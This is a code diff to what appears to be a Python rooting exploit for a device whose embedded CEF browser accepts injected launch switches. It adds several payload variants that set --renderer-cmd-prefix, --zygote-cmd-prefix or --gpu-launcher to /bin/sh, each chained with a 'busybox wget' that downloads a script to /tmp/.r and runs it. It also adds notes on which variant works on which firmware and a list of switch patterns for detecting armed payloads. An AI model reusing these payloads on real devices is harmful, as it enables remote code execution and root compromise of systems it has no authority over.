@@ -46,7 +46,29 @@ SWITCH_LIMIT = 245
 SCRIPT_PATH = "/tmp/.r"
 
 
-def payload(server, port, cdp_port=9222, gui=BROWSER_BINARY, flag_path=FLAG_PATH):
+# The ways of getting the hub's browser to run a shell, in the order a run
+# tries them. Each is (switches, whether the browser arrives as $1).
+#
+#   renderer  what every release so far has used. Proven on WAE 72, and dead on
+#             WAE 67: it names --browser-subprocess-path, and on that firmware
+#             naming that path stops the browser rendering even when nothing
+#             can execute.
+#   zygote    the two-word prefix, no subprocess path. Linux launches the
+#             zygote directly rather than through the service manager that
+#             WAE 67 has no native services for, which makes it the likeliest
+#             to survive there. Renders and executes on WAE 72.
+#   gpu       the same on the GPU process, which exists even when nothing is
+#             drawn. Renders and executes on WAE 72.
+SHAPES = {
+    "renderer": (("--renderer-cmd-prefix=/bin/sh", "--gpu-launcher=/bin/sh",
+                  "--browser-subprocess-path=%(flag)s"), False),
+    "zygote": (("--zygote-cmd-prefix='/bin/sh %(flag)s'",), True),
+    "gpu": (("--gpu-launcher='/bin/sh %(flag)s'",), True),
+}
+SHAPE_ORDER = ("renderer", "zygote", "gpu")
+
+
+def payload(server, port, cdp_port=9222, gui=BROWSER_BINARY, flag_path=FLAG_PATH, shape="renderer"):
     """The polyglot flag_devtools string: a CEF switch list and a tiny script.
 
     All it does is fetch the real script and run it. That keeps this string far
@@ -64,13 +86,18 @@ def payload(server, port, cdp_port=9222, gui=BROWSER_BINARY, flag_path=FLAG_PATH
     multiplies: 7 launchers and 19 browsers in 30 seconds, measured.
     """
     url = "http://%s:%d/s" % (server, port)
+    if shape not in SHAPES:
+        raise ValueError("no payload shape called %r" % shape)
+    switches, argv0 = SHAPES[shape]
+    switches = [sw % {"flag": flag_path} for sw in switches]
+    # Where the switch file reaches the shell through the prefix, the browser
+    # is already $1 and naming a path of our own would throw away the
+    # arguments CEF gave the child - which is what multiplied browsers once.
     script = ";".join([
         "busybox wget -q -O %s %s" % (SCRIPT_PATH, url),
         "sh %s" % SCRIPT_PATH,
-        'exec %s "$@"' % gui,
+        'exec "$@"' if argv0 else 'exec %s "$@"' % gui,
     ])
-    switches = ["--renderer-cmd-prefix=/bin/sh", "--gpu-launcher=/bin/sh",
-                "--browser-subprocess-path=%s" % flag_path]
     if cdp_port:
         switches.insert(0, "--remote-debugging-port=%d" % cdp_port)
     out = "%s ;%s;" % (" ".join(switches), script)
@@ -118,7 +145,14 @@ def run_script(server, port, agent_path=AGENT_PATH, browser=BROWSER_BINARY):
 # two halves of the trick - the shell injection and the switch that makes CEF
 # run the file through /bin/sh - so neither can be absent from a live payload,
 # and a check against them cannot rot the way a check against a path did.
-PAYLOAD_MARKS = (SCRIPT_PATH, "--renderer-cmd-prefix=")
+# A payload is the script path plus some way of getting a shell to run the
+# file. The second half is a list and not one switch on purpose: when a new
+# shape was added that prefixes the zygote instead of the renderer, a check
+# for the renderer switch alone called it "not a payload" - which would have
+# let `clear_payload` report a unit clean with root still armed on it.
+PAYLOAD_HOOKS = ("--renderer-cmd-prefix=", "--zygote-cmd-prefix=",
+                 "--gpu-launcher=", "--utility-cmd-prefix=",
+                 "--browser-subprocess-path=")
 
 
 def looks_like_payload(text):
@@ -128,7 +162,7 @@ def looks_like_payload(text):
     was removed. Testing for something the payload no longer contains made the
     first fail on every stock unit and the second pass on every unit.
     """
-    return bool(text) and all(m in text for m in PAYLOAD_MARKS)
+    return bool(text) and SCRIPT_PATH in text and any(h in text for h in PAYLOAD_HOOKS)
 
 
 def plain_switches(cdp_port=9222):
@@ -633,8 +667,10 @@ class Control:
     def run_script(self):
         return run_script(self.advertise, self.port)
 
-    def payload(self, cdp_port=9222, gui=GUI_BINARY):
-        return payload(self.advertise, self.port, cdp_port=cdp_port, gui=gui)
+    def payload(self, cdp_port=9222, gui=GUI_BINARY, shape="renderer",
+                flag_path=FLAG_PATH):
+        return payload(self.advertise, self.port, cdp_port=cdp_port, gui=gui,
+                       shape=shape, flag_path=flag_path)
 
     # ---- agent side -----------------------------------------------------
     STAND_DOWN = json.dumps({"op": "exit", "id": -1, "rm": []})
